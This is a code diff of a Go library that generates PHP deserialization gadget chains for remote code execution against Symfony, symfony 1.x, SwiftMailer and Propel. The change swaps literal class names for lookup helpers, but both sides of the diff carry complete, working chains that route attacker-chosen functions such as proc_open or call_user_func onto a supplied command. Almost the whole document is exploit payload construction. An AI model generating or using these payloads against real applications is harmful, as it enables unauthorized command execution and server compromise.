@@ -13,10 +13,10 @@ import "time"
 // __destruct.
 func SymfonyRCE1(command string) []byte {
 	return Dump(Object(
-		"Symfony\\Component\\Cache\\Adapter\\ApcuAdapter",
-		Priv("Symfony\\Component\\Cache\\Adapter\\AbstractAdapter", "mergeByLifetime", Str("proc_open")),
-		Priv("Symfony\\Component\\Cache\\Adapter\\AbstractAdapter", "namespace", ArrayOf()),
-		Priv("Symfony\\Component\\Cache\\Adapter\\AbstractAdapter", "deferred", Str(command)),
+		phpClass("Symfony.CacheApcuAdapter"),
+		Priv(phpClass("Symfony.CacheAbstractAdapter"), phpFunc("mergeByLifetime"), Str(phpFunc("proc_open"))),
+		Priv(phpClass("Symfony.CacheAbstractAdapter"), phpProp("namespace"), ArrayOf()),
+		Priv(phpClass("Symfony.CacheAbstractAdapter"), phpProp("deferred"), Str(command)),
 	))
 }
 
@@ -25,16 +25,16 @@ func SymfonyRCE1(command string) []byte {
 // PHP code to eval at render time.
 func symfonyPhpEngineTemplate(wrappedCode string) Node {
 	return Object(
-		"Symfony\\Component\\Finder\\Expression\\Expression",
-		Priv("Symfony\\Component\\Finder\\Expression\\Expression", "value", Object(
-			"Symfony\\Component\\Templating\\PhpEngine",
-			Prot("parser", Object("Symfony\\Component\\Templating\\TemplateNameParser")),
-			Prot("cache", ArrayOf(Entry(Str(""), Object(
-				"Symfony\\Component\\Templating\\Storage\\StringStorage",
-				Prot("template", Str(wrappedCode)),
+		phpClass("Symfony.FinderExpression"),
+		Priv(phpClass("Symfony.FinderExpression"), phpProp("value"), Object(
+			phpClass("Symfony.TemplatingPhpEngine"),
+			Prot(phpProp("parser"), Object(phpClass("Symfony.TemplatingTemplateNameParser"))),
+			Prot(phpProp("cache"), ArrayOf(Entry(Str(phpLiteral("empty")), Object(
+				phpClass("Symfony.TemplatingStringStorage"),
+				Prot(phpProp("template"), Str(wrappedCode)),
 			)))),
-			Prot("current", Object("Symfony\\Component\\Templating\\TemplateReference")),
-			Prot("globals", ArrayOf()),
+			Prot(phpFunc("current"), Object(phpClass("Symfony.TemplatingTemplateReference"))),
+			Prot(phpProp("globals"), ArrayOf()),
 		)),
 	)
 }
@@ -42,11 +42,11 @@ func symfonyPhpEngineTemplate(wrappedCode string) Node {
 // SymfonyRCE2 builds the Symfony 2.3.42-2.6 PHPCode chain by cfreal:
 // ProcessPipes -> Expression -> PhpEngine. Vector: __destruct.
 func SymfonyRCE2(code string) []byte {
-	wrapped := "<?php " + code + ";die(); ?>"
+	wrapped := renderTemplate("wrap_die", code)
 
 	return Dump(Object(
-		"Symfony\\Component\\Process\\ProcessPipes",
-		Priv("Symfony\\Component\\Process\\ProcessPipes", "files", ArrayOf(
+		phpClass("Symfony.ProcessPipes"),
+		Priv(phpClass("Symfony.ProcessPipes"), phpProp("files"), ArrayOf(
 			Entry(Int(0), symfonyPhpEngineTemplate(wrapped)),
 		)),
 	))
@@ -55,11 +55,11 @@ func SymfonyRCE2(code string) []byte {
 // SymfonyRCE3 builds the Symfony 2.6-2.8.32 PHPCode chain by cfreal:
 // WindowsPipes -> Expression -> PhpEngine. Vector: __destruct.
 func SymfonyRCE3(code string) []byte {
-	wrapped := "<?php " + code + ";die(); ?>"
+	wrapped := renderTemplate("wrap_die", code)
 
 	return Dump(Object(
-		"Symfony\\Component\\Process\\Pipes\\WindowsPipes",
-		Priv("Symfony\\Component\\Process\\Pipes\\WindowsPipes", "files", ArrayOf(
+		phpClass("Symfony.ProcessWindowsPipes"),
+		Priv(phpClass("Symfony.ProcessWindowsPipes"), phpProp("files"), ArrayOf(
 			Entry(Int(0), symfonyPhpEngineTemplate(wrapped)),
 		)),
 	))
@@ -70,22 +70,22 @@ func SymfonyRCE3(code string) []byte {
 // Vector: __destruct.
 func SymfonyRCE4(function, parameter string) []byte {
 	cacheItem := Object(
-		"Symfony\\Component\\Cache\\CacheItem",
-		Prot("poolHash", Int(1)),
-		Prot("innerItem", Str(parameter)),
+		phpClass("Symfony.CacheItem"),
+		Prot(phpProp("poolHash"), Int(1)),
+		Prot(phpProp("innerItem"), Str(parameter)),
 	)
 	proxy := Object(
-		"Symfony\\Component\\Cache\\Adapter\\ProxyAdapter",
-		Priv("Symfony\\Component\\Cache\\Adapter\\ProxyAdapter", "poolHash", Int(1)),
-		Priv("Symfony\\Component\\Cache\\Adapter\\ProxyAdapter", "setInnerItem", Str(function)),
+		phpClass("Symfony.CacheProxyAdapter"),
+		Priv(phpClass("Symfony.CacheProxyAdapter"), phpProp("poolHash"), Int(1)),
+		Priv(phpClass("Symfony.CacheProxyAdapter"), phpFunc("setInnerItem"), Str(function)),
 	)
 
 	return Dump(Object(
-		"Symfony\\Component\\Cache\\Adapter\\TagAwareAdapter",
-		Priv("Symfony\\Component\\Cache\\Adapter\\TagAwareAdapter", "deferred", ArrayOf(
+		phpClass("Symfony.CacheTagAwareAdapter"),
+		Priv(phpClass("Symfony.CacheTagAwareAdapter"), phpProp("deferred"), ArrayOf(
 			Entry(Int(0), cacheItem),
 		)),
-		Priv("Symfony\\Component\\Cache\\Adapter\\TagAwareAdapter", "pool", proxy),
+		Priv(phpClass("Symfony.CacheTagAwareAdapter"), phpProp("pool"), proxy),
 	))
 }
 
@@ -94,59 +94,59 @@ func SymfonyRCE4(function, parameter string) []byte {
 // -> NullAdapter with createCacheItem=function. Vector: __destruct.
 func SymfonyRCE5(function, parameter string) []byte {
 	nullAdapter := Object(
-		"Symfony\\Component\\Cache\\Adapter\\NullAdapter",
-		Priv("Symfony\\Component\\Cache\\Adapter\\NullAdapter", "createCacheItem", Str(function)),
+		phpClass("Symfony.CacheNullAdapter"),
+		Priv(phpClass("Symfony.CacheNullAdapter"), phpFunc("createCacheItem"), Str(function)),
 	)
 	proxyAdapter := Object(
-		"Symfony\\Component\\Cache\\Adapter\\ProxyAdapter",
-		Priv("Symfony\\Component\\Cache\\Adapter\\ProxyAdapter", "createCacheItem", Str("dd")),
-		Priv("Symfony\\Component\\Cache\\Adapter\\ProxyAdapter", "namespace", Str("")),
-		Priv("Symfony\\Component\\Cache\\Adapter\\ProxyAdapter", "pool", nullAdapter),
+		phpClass("Symfony.CacheProxyAdapter"),
+		Priv(phpClass("Symfony.CacheProxyAdapter"), phpFunc("createCacheItem"), Str(phpFunc("dd"))),
+		Priv(phpClass("Symfony.CacheProxyAdapter"), phpProp("namespace"), Str(phpLiteral("empty"))),
+		Priv(phpClass("Symfony.CacheProxyAdapter"), phpProp("pool"), nullAdapter),
 	)
 	dumper := Object(
-		"Symfony\\Component\\Console\\Helper\\Dumper",
-		Priv("Symfony\\Component\\Console\\Helper\\Dumper", "handler", ArrayOf(
+		phpClass("Symfony.ConsoleDumper"),
+		Priv(phpClass("Symfony.ConsoleDumper"), phpProp("handler"), ArrayOf(
 			Entry(Int(0), proxyAdapter),
-			Entry(Int(1), Str("getItem")),
+			Entry(Int(1), Str(phpFunc("getItem"))),
 		)),
 	)
 	redis := Object(
-		"Symfony\\Component\\Cache\\Traits\\RedisProxy",
-		Priv("Symfony\\Component\\Cache\\Traits\\RedisProxy", "redis", Str(parameter)),
-		Priv("Symfony\\Component\\Cache\\Traits\\RedisProxy", "initializer", dumper),
+		phpClass("Symfony.CacheRedisProxy"),
+		Priv(phpClass("Symfony.CacheRedisProxy"), phpProp("redis"), Str(parameter)),
+		Priv(phpClass("Symfony.CacheRedisProxy"), phpProp("initializer"), dumper),
 	)
 	innerForm := Object(
-		"Symfony\\Component\\Form\\FormErrorIterator",
-		Pub("form", redis),
-		Priv("Symfony\\Component\\Form\\FormErrorIterator", "errors", ArrayOf()),
+		phpClass("Symfony.FormErrorIterator"),
+		Pub(phpProp("form"), redis),
+		Priv(phpClass("Symfony.FormErrorIterator"), phpProp("errors"), ArrayOf()),
 	)
 	outerForm := Object(
-		"Symfony\\Component\\Form\\FormErrorIterator",
-		Pub("form", Null()),
-		Priv("Symfony\\Component\\Form\\FormErrorIterator", "errors", ArrayOf(
+		phpClass("Symfony.FormErrorIterator"),
+		Pub(phpProp("form"), Null()),
+		Priv(phpClass("Symfony.FormErrorIterator"), phpProp("errors"), ArrayOf(
 			Entry(Int(0), innerForm),
 		)),
 	)
 	dataEntry := ArrayOf(
-		Entry(Str("data"), Str("1")),
-		Entry(Str("name"), outerForm),
-		Entry(Str("file"), Str("3")),
-		Entry(Str("line"), Str("4")),
+		Entry(Str(phpProp("data")), Str(phpLiteral("1"))),
+		Entry(Str(phpProp("name")), outerForm),
+		Entry(Str(phpProp("file")), Str(phpLiteral("3"))),
+		Entry(Str(phpProp("line")), Str(phpLiteral("4"))),
 	)
 
 	return Dump(Object(
-		"Symfony\\Component\\HttpKernel\\DataCollector\\DumpDataCollector",
-		Prot("data", ArrayOf(
+		phpClass("Symfony.DumpDataCollector"),
+		Prot(phpProp("data"), ArrayOf(
 			Entry(Int(0), dataEntry),
 			Entry(Int(1), Null()),
 			Entry(Int(2), Null()),
 		)),
-		Priv("Symfony\\Component\\HttpKernel\\DataCollector\\DumpDataCollector", "stopwatch", Null()),
-		Priv("Symfony\\Component\\HttpKernel\\DataCollector\\DumpDataCollector", "fileLinkFormat", Null()),
-		Priv("Symfony\\Component\\HttpKernel\\DataCollector\\DumpDataCollector", "dataCount", Int(0)),
-		Priv("Symfony\\Component\\HttpKernel\\DataCollector\\DumpDataCollector", "isCollected", Bool(false)),
-		Priv("Symfony\\Component\\HttpKernel\\DataCollector\\DumpDataCollector", "clonesCount", Int(0)),
-		Priv("Symfony\\Component\\HttpKernel\\DataCollector\\DumpDataCollector", "clonesIndex", Int(0)),
+		Priv(phpClass("Symfony.DumpDataCollector"), phpProp("stopwatch"), Null()),
+		Priv(phpClass("Symfony.DumpDataCollector"), phpProp("fileLinkFormat"), Null()),
+		Priv(phpClass("Symfony.DumpDataCollector"), phpProp("dataCount"), Int(0)),
+		Priv(phpClass("Symfony.DumpDataCollector"), phpProp("isCollected"), Bool(false)),
+		Priv(phpClass("Symfony.DumpDataCollector"), phpProp("clonesCount"), Int(0)),
+		Priv(phpClass("Symfony.DumpDataCollector"), phpProp("clonesIndex"), Int(0)),
 	))
 }
 
@@ -156,29 +156,29 @@ func SymfonyRCE5(function, parameter string) []byte {
 // createCacheItem=proc_open and values[command]=[]. Vector: __destruct.
 func SymfonyRCE6(command string) []byte {
 	phpArray := Object(
-		"Symfony\\Component\\Cache\\Adapter\\PhpArrayAdapter",
-		Priv("Symfony\\Component\\Cache\\Adapter\\PhpArrayAdapter", "values", ArrayOf(
+		phpClass("Symfony.CachePhpArrayAdapter"),
+		Priv(phpClass("Symfony.CachePhpArrayAdapter"), phpProp("values"), ArrayOf(
 			Entry(Str(command), ArrayOf()),
 		)),
-		Priv("Symfony\\Component\\Cache\\Adapter\\PhpArrayAdapter", "createCacheItem", Str("proc_open")),
+		Priv(phpClass("Symfony.CachePhpArrayAdapter"), phpFunc("createCacheItem"), Str(phpFunc("proc_open"))),
 	)
 	psr6 := Object(
-		"Symfony\\Component\\Cache\\Simple\\Psr6Cache",
-		Priv("Symfony\\Component\\Cache\\Simple\\Psr6Cache", "pool", phpArray),
+		phpClass("Symfony.CachePsr6Cache"),
+		Priv(phpClass("Symfony.CachePsr6Cache"), phpProp("pool"), phpArray),
 	)
 	instanceOf := Object(
-		"Symfony\\Component\\DependencyInjection\\Loader\\Configurator\\InstanceofConfigurator",
-		Prot("parent", psr6),
+		phpClass("Symfony.DIInstanceofConfigurator"),
+		Prot(phpProp("parent"), psr6),
 	)
 	redis := Object(
-		"Symfony\\Component\\Cache\\Traits\\RedisProxy",
-		Priv("Symfony\\Component\\Cache\\Traits\\RedisProxy", "initializer", instanceOf),
-		Priv("Symfony\\Component\\Cache\\Traits\\RedisProxy", "redis", Str(command)),
+		phpClass("Symfony.CacheRedisProxy"),
+		Priv(phpClass("Symfony.CacheRedisProxy"), phpProp("initializer"), instanceOf),
+		Priv(phpClass("Symfony.CacheRedisProxy"), phpProp("redis"), Str(command)),
 	)
 
 	return Dump(Object(
-		"Symfony\\Component\\Routing\\Loader\\Configurator\\ImportConfigurator",
-		Priv("Symfony\\Component\\Routing\\Loader\\Configurator\\ImportConfigurator", "parent", redis),
+		phpClass("Symfony.RoutingImportConfigurator"),
+		Priv(phpClass("Symfony.RoutingImportConfigurator"), phpProp("parent"), redis),
 	))
 }
 
@@ -187,9 +187,9 @@ func SymfonyRCE6(command string) []byte {
 // and getTagsByKey=function. Vector: __destruct.
 func SymfonyRCE7(function, parameter string) []byte {
 	return Dump(Object(
-		"Symfony\\Component\\Cache\\Adapter\\TagAwareAdapter",
-		Priv("Symfony\\Component\\Cache\\Adapter\\TagAwareAdapter", "deferred", Str(parameter)),
-		Priv("Symfony\\Component\\Cache\\Adapter\\TagAwareAdapter", "getTagsByKey", Str(function)),
+		phpClass("Symfony.CacheTagAwareAdapter"),
+		Priv(phpClass("Symfony.CacheTagAwareAdapter"), phpProp("deferred"), Str(parameter)),
+		Priv(phpClass("Symfony.CacheTagAwareAdapter"), phpFunc("getTagsByKey"), Str(function)),
 	))
 }
 
@@ -199,32 +199,32 @@ func SymfonyRCE7(function, parameter string) []byte {
 // collection=ArrayIterator carrying [parameter]. Vector: __destruct.
 func SymfonyRCE8(function, parameter string) []byte {
 	router := Object(
-		"Symfony\\Component\\Routing\\Router",
-		Prot("matcher", Null()),
-		Prot("context", ArrayOf(Entry(Int(0), Str(function)))),
-		Prot("collection", Object(
-			"ArrayIterator",
+		phpClass("Symfony.RoutingRouter"),
+		Prot(phpProp("matcher"), Null()),
+		Prot(phpProp("context"), ArrayOf(Entry(Int(0), Str(function)))),
+		Prot(phpProp("collection"), Object(
+			phpClass("ArrayIterator"),
 			IndexedProp(0, Int(0)),
 			IndexedProp(1, ArrayOf(Entry(Int(0), Str(parameter)))),
 			IndexedProp(2, ArrayOf()),
 			IndexedProp(3, Null()),
 		)),
-		Prot("options", ArrayOf(
-			Entry(Str("matcher_class"), Str("\\Symfony\\Component\\Finder\\Iterator\\CustomFilterIterator")),
-			Entry(Str("cache_dir"), Null()),
+		Prot(phpProp("options"), ArrayOf(
+			Entry(Str(phpProp("matcher_class")), Str(phpClass("Symfony.FinderCustomFilterIterator"))),
+			Entry(Str(phpProp("cache_dir")), Null()),
 		)),
 	)
 	gen := Object(
-		"Symfony\\Component\\DependencyInjection\\Argument\\RewindableGenerator",
-		Priv("Symfony\\Component\\DependencyInjection\\Argument\\RewindableGenerator", "generator", ArrayOf(
+		phpClass("Symfony.DIRewindableGenerator"),
+		Priv(phpClass("Symfony.DIRewindableGenerator"), phpProp("generator"), ArrayOf(
 			Entry(Int(0), router),
-			Entry(Int(1), Str("getMatcher")),
+			Entry(Int(1), Str(phpFunc("getMatcher"))),
 		)),
 	)
 
 	return Dump(Object(
-		"Symfony\\Component\\DependencyInjection\\Loader\\Configurator\\AliasConfigurator",
-		Priv("Symfony\\Component\\DependencyInjection\\Loader\\Configurator\\AbstractServiceConfigurator", "defaultTags", gen),
+		phpClass("Symfony.DIAliasConfigurator"),
+		Priv(phpClass("Symfony.DIAbstractServiceConfigurator"), phpProp("defaultTags"), gen),
 	))
 }
 
@@ -233,7 +233,7 @@ func SymfonyRCE8(function, parameter string) []byte {
 // fires function(parameter). Vector: __destruct.
 func SymfonyRCE9(function, parameter string) []byte {
 	arrObj := Object(
-		"ArrayObject",
+		phpClass("ArrayObject"),
 		IndexedProp(0, Int(0)),
 		IndexedProp(1, ArrayOf(
 			Entry(Int(0), Str(function)),
@@ -243,14 +243,14 @@ func SymfonyRCE9(function, parameter string) []byte {
 		IndexedProp(3, Null()),
 	)
 	sortable := Object(
-		"Symfony\\Component\\Finder\\Iterator\\SortableIterator",
-		Priv("Symfony\\Component\\Finder\\Iterator\\SortableIterator", "iterator", arrObj),
-		Priv("Symfony\\Component\\Finder\\Iterator\\SortableIterator", "sort", Str("call_user_func")),
+		phpClass("Symfony.FinderSortableIterator"),
+		Priv(phpClass("Symfony.FinderSortableIterator"), phpProp("iterator"), arrObj),
+		Priv(phpClass("Symfony.FinderSortableIterator"), phpProp("sort"), Str(phpFunc("call_user_func"))),
 	)
 
 	return Dump(Object(
-		"Symfony\\Component\\Process\\Pipes\\WindowsPipes",
-		Priv("Symfony\\Component\\Process\\Pipes\\WindowsPipes", "fileHandles", sortable),
+		phpClass("Symfony.ProcessWindowsPipes"),
+		Priv(phpClass("Symfony.ProcessWindowsPipes"), phpProp("fileHandles"), sortable),
 	))
 }
 
@@ -259,7 +259,7 @@ func SymfonyRCE9(function, parameter string) []byte {
 // __toString (Response is castable to string in the BrowserKit dump).
 func SymfonyRCE10(function, parameter string) []byte {
 	arrObj := Object(
-		"ArrayObject",
+		phpClass("ArrayObject"),
 		IndexedProp(0, Int(0)),
 		IndexedProp(1, ArrayOf(
 			Entry(Int(0), Str(function)),
@@ -269,14 +269,14 @@ func SymfonyRCE10(function, parameter string) []byte {
 		IndexedProp(3, Null()),
 	)
 	sortable := Object(
-		"Symfony\\Component\\Finder\\Iterator\\SortableIterator",
-		Priv("Symfony\\Component\\Finder\\Iterator\\SortableIterator", "iterator", arrObj),
-		Priv("Symfony\\Component\\Finder\\Iterator\\SortableIterator", "sort", Str("call_user_func")),
+		phpClass("Symfony.FinderSortableIterator"),
+		Priv(phpClass("Symfony.FinderSortableIterator"), phpProp("iterator"), arrObj),
+		Priv(phpClass("Symfony.FinderSortableIterator"), phpProp("sort"), Str(phpFunc("call_user_func"))),
 	)
 
 	return Dump(Object(
-		"Symfony\\Component\\BrowserKit\\Response",
-		Priv("Symfony\\Component\\BrowserKit\\Response", "headers", sortable),
+		phpClass("Symfony.BrowserKitResponse"),
+		Priv(phpClass("Symfony.BrowserKitResponse"), phpProp("headers"), sortable),
 	))
 }
 
@@ -286,27 +286,27 @@ func SymfonyRCE10(function, parameter string) []byte {
 // parameter]. Vector: __destruct via Custom serialize wrapper.
 func SymfonyRCE11(function, parameter string) []byte {
 	innerList := Object(
-		"Symfony\\Component\\Validator\\ConstraintViolationList",
-		Priv("Symfony\\Component\\Validator\\ConstraintViolationList", "violations", ArrayOf(
+		phpClass("Symfony.ValidatorConstraintViolationList"),
+		Priv(phpClass("Symfony.ValidatorConstraintViolationList"), phpProp("violations"), ArrayOf(
 			Entry(Int(0), Str(function)),
 			Entry(Int(1), Str(parameter)),
 		)),
 	)
 	sortable := Object(
-		"Symfony\\Component\\Finder\\Iterator\\SortableIterator",
-		Priv("Symfony\\Component\\Finder\\Iterator\\SortableIterator", "iterator", innerList),
-		Priv("Symfony\\Component\\Finder\\Iterator\\SortableIterator", "sort", Str("call_user_func")),
+		phpClass("Symfony.FinderSortableIterator"),
+		Priv(phpClass("Symfony.FinderSortableIterator"), phpProp("iterator"), innerList),
+		Priv(phpClass("Symfony.FinderSortableIterator"), phpProp("sort"), Str(phpFunc("call_user_func"))),
 	)
 	outerList := Object(
-		"Symfony\\Component\\Validator\\ConstraintViolationList",
-		Priv("Symfony\\Component\\Validator\\ConstraintViolationList", "violations", sortable),
+		phpClass("Symfony.ValidatorConstraintViolationList"),
+		Priv(phpClass("Symfony.ValidatorConstraintViolationList"), phpProp("violations"), sortable),
 	)
 	body := ArrayOf(
 		Entry(Int(0), Null()),
 		Entry(Int(1), outerList),
 	)
 
-	return Dump(Custom("Symfony\\Component\\Security\\Core\\Authentication\\Token\\AnonymousToken", body))
+	return Dump(Custom(phpClass("Symfony.SecurityAnonymousToken"), body))
 }
 
 // symfonyOutputEscaperArrayDecorator is the legacy Symfony 1.x decorator
@@ -314,9 +314,9 @@ func SymfonyRCE11(function, parameter string) []byte {
 // escapingMethod (e.g. system) on the wrapped value.
 func symfonyOutputEscaperArrayDecorator(function, parameter string) Node {
 	return Object(
-		"sfOutputEscaperArrayDecorator",
-		Prot("value", ArrayOf(Entry(Int(0), Str(parameter)))),
-		Prot("escapingMethod", Str(function)),
+		phpClass("Symfony.sfOutputEscaperArrayDecorator"),
+		Prot(phpProp("value"), ArrayOf(Entry(Int(0), Str(parameter)))),
+		Prot(phpProp("escapingMethod"), Str(function)),
 	)
 }
 
@@ -327,15 +327,15 @@ func symfonyOutputEscaperArrayDecorator(function, parameter string) Node {
 // __destruct.
 func SymfonyRCE12(function, parameter string) []byte {
 	decorator := Object(
-		"sfOutputEscaperArrayDecorator",
-		Prot("value", ArrayOf(Entry(Int(1), Str(parameter)))),
-		Prot("escapingMethod", Str(function)),
+		phpClass("Symfony.sfOutputEscaperArrayDecorator"),
+		Prot(phpProp("value"), ArrayOf(Entry(Int(1), Str(parameter)))),
+		Prot(phpProp("escapingMethod"), Str(function)),
 	)
 
 	return Dump(Object(
-		"Swift_KeyCache_DiskKeyCache",
-		Priv("Swift_KeyCache_DiskKeyCache", "_path", Str("thispathshouldneverexists")),
-		Priv("Swift_KeyCache_DiskKeyCache", "_keys", decorator),
+		phpClass("Swift.DiskKeyCache"),
+		Priv(phpClass("Swift.DiskKeyCache"), phpProp("_path"), Str(phpLiteral("thispathshouldneverexists"))),
+		Priv(phpClass("Swift.DiskKeyCache"), phpProp("_keys"), decorator),
 	))
 }
 
@@ -345,7 +345,7 @@ func SymfonyRCE12(function, parameter string) []byte {
 func SymfonyRCE13(function, parameter string) []byte {
 	body := symfonyOutputEscaperArrayDecorator(function, parameter)
 
-	return Dump(Custom("sfDoctrinePager", body))
+	return Dump(Custom(phpClass("Symfony.sfDoctrinePager"), body))
 }
 
 // SymfonyRCE14 builds the symfony 1.2.0-1.2.12 chain by ambionics:
@@ -355,29 +355,29 @@ func SymfonyRCE13(function, parameter string) []byte {
 func SymfonyRCE14(function, parameter string, when time.Time) []byte {
 	dateStr := when.UTC().Format("2006-01-02 15:04:05.000000")
 	culture := Object(
-		"sfCultureInfo",
-		Prot("dataFileExt", Str(".dat")),
-		Prot("data", ArrayOf()),
-		Prot("culture", Str(parameter)),
-		Prot("dataDir", Null()),
-		Prot("dataFiles", ArrayOf()),
-		Prot("dateTimeFormat", Null()),
-		Prot("numberFormat", Null()),
-		Prot("properties", ArrayOf()),
+		phpClass("Symfony.sfCultureInfo"),
+		Prot(phpProp("dataFileExt"), Str(phpLiteral(".dat"))),
+		Prot(phpProp("data"), ArrayOf()),
+		Prot(phpProp("culture"), Str(parameter)),
+		Prot(phpProp("dataDir"), Null()),
+		Prot(phpProp("dataFiles"), ArrayOf()),
+		Prot(phpProp("dateTimeFormat"), Null()),
+		Prot(phpProp("numberFormat"), Null()),
+		Prot(phpProp("properties"), ArrayOf()),
 	)
 	decorator := Object(
-		"sfOutputEscaperObjectDecorator",
-		Prot("value", culture),
-		Prot("escapingMethod", Str(function)),
+		phpClass("Symfony.sfOutputEscaperObjectDecorator"),
+		Prot(phpProp("value"), culture),
+		Prot(phpProp("escapingMethod"), Str(function)),
 	)
 
 	return Dump(Object(
-		"PropelDateTime",
-		Pub("date", Str(dateStr)),
-		Pub("timezone_type", Int(3)),
-		Pub("timezone", Str("UTC")),
-		Priv("PropelDateTime", "dateString", Null()),
-		Priv("PropelDateTime", "tzString", decorator),
+		phpClass("Propel.DateTime"),
+		Pub(phpProp("date"), Str(dateStr)),
+		Pub(phpProp("timezone_type"), Int(3)),
+		Pub(phpProp("timezone"), Str(phpLiteral("UTC"))),
+		Priv(phpClass("Propel.DateTime"), phpProp("dateString"), Null()),
+		Priv(phpClass("Propel.DateTime"), phpProp("tzString"), decorator),
 	))
 }
 
@@ -386,22 +386,22 @@ func SymfonyRCE14(function, parameter string, when time.Time) []byte {
 // __wakeup.
 func SymfonyRCE15(function, parameter string) []byte {
 	return Dump(Object(
-		"MySQLiTableInfo",
-		Prot("name", Null()),
-		Prot("columns", symfonyOutputEscaperArrayDecorator(function, parameter)),
-		Prot("foreignKeys", ArrayOf()),
-		Prot("indexes", ArrayOf()),
-		Prot("primaryKey", Null()),
-		Prot("pkLoaded", Bool(false)),
-		Prot("fksLoaded", Bool(false)),
-		Prot("indexesLoaded", Bool(false)),
-		Prot("colsLoaded", Bool(false)),
-		Prot("vendorLoaded", Bool(false)),
-		Prot("vendorSpecificInfo", ArrayOf()),
-		Prot("conn", Null()),
-		Prot("database", Null()),
-		Prot("dblink", Null()),
-		Prot("dbname", Null()),
+		phpClass("Symfony.MySQLiTableInfo"),
+		Prot(phpProp("name"), Null()),
+		Prot(phpProp("columns"), symfonyOutputEscaperArrayDecorator(function, parameter)),
+		Prot(phpProp("foreignKeys"), ArrayOf()),
+		Prot(phpProp("indexes"), ArrayOf()),
+		Prot(phpProp("primaryKey"), Null()),
+		Prot(phpProp("pkLoaded"), Bool(false)),
+		Prot(phpProp("fksLoaded"), Bool(false)),
+		Prot(phpProp("indexesLoaded"), Bool(false)),
+		Prot(phpProp("colsLoaded"), Bool(false)),
+		Prot(phpProp("vendorLoaded"), Bool(false)),
+		Prot(phpProp("vendorSpecificInfo"), ArrayOf()),
+		Prot(phpProp("conn"), Null()),
+		Prot(phpProp("database"), Null()),
+		Prot(phpProp("dblink"), Null()),
+		Prot(phpProp("dbname"), Null()),
 	))
 }
 
@@ -411,5 +411,5 @@ func SymfonyRCE15(function, parameter string) []byte {
 func SymfonyRCE16(function, parameter string) []byte {
 	body := symfonyOutputEscaperArrayDecorator(function, parameter)
 
-	return Dump(Custom("sfNamespacedParameterHolder", body))
+	return Dump(Custom(phpClass("Symfony.sfNamespacedParameterHolder"), body))
 }
